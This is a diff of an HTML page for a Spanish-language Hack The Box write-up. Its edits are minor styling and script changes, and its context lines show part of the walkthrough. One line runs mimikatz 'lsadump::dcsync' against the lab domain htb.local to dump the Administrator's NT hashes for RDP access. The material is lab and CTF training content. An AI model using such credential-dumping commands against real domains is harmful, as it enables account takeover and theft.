@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -437,7 +436,7 @@ C:\Windows\system32></span>
 <br><h3 class="post-title">Extra - Access RDP</h3><br>
 
 <p class="plain-text">Solo como extra para no estar explotando la vulnerabilidad en cada conexión podemos hacer un <code class="language-plaintext highlighter-rouge">DCSync</code> para dumpear los hashes NT usando <code class="language-plaintext highlighter-rouge">mimikatz</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32> </span><span class="am">.\mimikatz.exe </span><span class="az">'lsadump::dcsync /domain:htb.local /user:Administrator' </span><span class="p">exit
 
   .#####.   mimikatz 2.2.0 (x64) #18362 Feb 29 2020 11:13:36
@@ -667,7 +666,7 @@ SERVICE_START_NAME: LocalSystem</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al revisar la fecha de <code class="language-plaintext highlighter-rouge">creacion</code> de los exe, encontramos que fueron creados en el año <code class="language-plaintext highlighter-rouge">2017</code> probablemente cuando se lanzo la maquina, estos parecen creados por <code class="language-plaintext highlighter-rouge">psexec</code> en la creacion de la maquina y en las pruebas se olvidaron de borrarlos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\> </span><span class="am">dir </span><span class="p">C:\Windows\EfuIvklz.exe
 
     Directory: C:\Windows
